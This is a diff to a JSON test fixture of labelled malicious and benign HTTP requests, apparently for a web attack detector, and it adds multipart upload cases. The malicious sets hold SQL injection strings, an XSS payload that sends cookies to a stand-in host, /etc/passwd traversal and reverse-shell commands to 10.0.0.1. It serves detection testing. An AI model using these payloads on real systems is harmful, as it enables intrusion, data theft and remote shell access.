@@ -15,7 +15,9 @@
       {"body": "username=admin%27+or+%27a%27%3D%27a&password=x"},
       {"body": "{\"email\": \"x@y.z' OR 1=1 #\", \"password\": \"a\"}", "headers": {"content-type": "application/json"}},
       {"headers": {"cookie": "session=abc; uid=1' or 1=1--"}},
-      {"query": "id=1%2527%2520or%25201%253D1"}
+      {"query": "id=1%2527%2520or%25201%253D1"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"id\"\r\n\r\n1' OR '1'='1\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\nJane\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"comment\"\r\n\r\nx\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"file\"; filename=\"a.txt\"\r\nContent-Type: text/plain\r\n\r\nhello\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"note\"\r\n\r\n1; DROP TABLE users\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ],
     "benign": [
       {"query": "q=O'Reilly books"},
@@ -29,7 +31,11 @@
       {"body": "{\"title\": \"Drop shipping 101\", \"tags\": [\"or\", \"and\"]}", "headers": {"content-type": "application/json"}},
       {"query": "email=o'neil@example.com"},
       {"query": "filter=price>=10 and price<=50"},
-      {"path": "/blog/2024/select-from-the-best"}
+      {"path": "/blog/2024/select-from-the-best"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\nJane\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\nJane\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"email\"\r\n\r\njane@example.com\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"comment\"\r\n\r\nThanks, it's great\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"title\"\r\n\r\nMeeting notes\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"file\"; filename=\"notes.txt\"\r\nContent-Type: text/plain\r\n\r\nAgenda for Monday:\r\n1. Budget\r\n2. Hiring\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"},
+      {"method": "POST", "path": "/profile/image", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"avatar\"; filename=\"photo.png\"\r\nContent-Type: image/png\r\n\r\nPNG-binary-bytes-not-shown\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ]
   },
   "xss": {
@@ -46,7 +52,9 @@
       {"query": "q=%253Cscript%253Ealert(1)%253C%252Fscript%253E"},
       {"query": "url=data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="},
       {"headers": {"referer": "https://example.com/?q=<script>fetch('//x/'+document.cookie)</script>"}},
-      {"query": "q='-prompt`1`-'"}
+      {"query": "q='-prompt`1`-'"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"bio\"\r\n\r\n<script>alert(document.cookie)</script>\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"file\"; filename=\"<img src=x onerror=alert(1)>.png\"\r\nContent-Type: image/png\r\n\r\nhello\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ],
     "benign": [
       {"query": "q=javascript: the good parts"},
@@ -60,7 +68,8 @@
       {"body": "{\"html\": \"<p class='intro'>Welcome</p>\"}", "headers": {"content-type": "application/json"}},
       {"query": "q=alert levels in the city"},
       {"headers": {"accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"}},
-      {"query": "q=document cookie policy"}
+      {"query": "q=document cookie policy"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"bio\"\r\n\r\nI love <3 cats and data science\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ]
   },
   "path_traversal": {
@@ -77,7 +86,8 @@
       {"query": "page=php://filter/convert.base64-encode/resource=index.php"},
       {"query": "url=file:///etc/passwd"},
       {"body": "path=..%2F..%2Fconfig%2Fdatabase.yml"},
-      {"path": "/download", "query": "name=..%5c..%5cboot.ini"}
+      {"path": "/download", "query": "name=..%5c..%5cboot.ini"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"file\"; filename=\"../../../etc/passwd\"\r\nContent-Type: text/plain\r\n\r\nx\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ],
     "benign": [
       {"path": "/static/css/main.css"},
@@ -91,7 +101,8 @@
       {"body": "{\"path\": \"images/2024/holiday.jpg\"}", "headers": {"content-type": "application/json"}},
       {"query": "q=etc and so on"},
       {"query": "url=https://example.com/a/b/c"},
-      {"path": "/files/my.passwords.txt"}
+      {"path": "/files/my.passwords.txt"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"file\"; filename=\"report-2024.pdf\"\r\nContent-Type: application/pdf\r\n\r\nreport\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ]
   },
   "command_injection": {
@@ -109,7 +120,8 @@
       {"body": "host=1.1.1.1%3B+nc+-e+%2Fbin%2Fsh+10.0.0.1+4444"},
       {"query": "file=a.txt & powershell -enc SQBFAFgA"},
       {"query": "q=x;bash -i >& /dev/tcp/10.0.0.1/8080 0>&1"},
-      {"query": "host=127.0.0.1%253Bls%2520-la"}
+      {"query": "host=127.0.0.1%253Bls%2520-la"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"host\"\r\n\r\n127.0.0.1; cat /etc/passwd\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ],
     "benign": [
       {"query": "q=salt & pepper"},
@@ -124,7 +136,8 @@
       {"query": "q=price: $(10) off"},
       {"body": "{\"cmd\": \"save\", \"ids\": [1, 2, 3]}", "headers": {"content-type": "application/json"}},
       {"headers": {"accept-language": "en-US,en;q=0.9"}},
-      {"query": "q=sh*t happens"}
+      {"query": "q=sh*t happens"},
+      {"method": "POST", "path": "/upload", "headers": {"content-type": "multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW"}, "body": "------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"host\"\r\n\r\nexample.com\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW\r\nContent-Disposition: form-data; name=\"port\"\r\n\r\n8080\r\n------WebKitFormBoundary7MA4YWxkTrZu0gW--\r\n"}
     ]
   }
 }
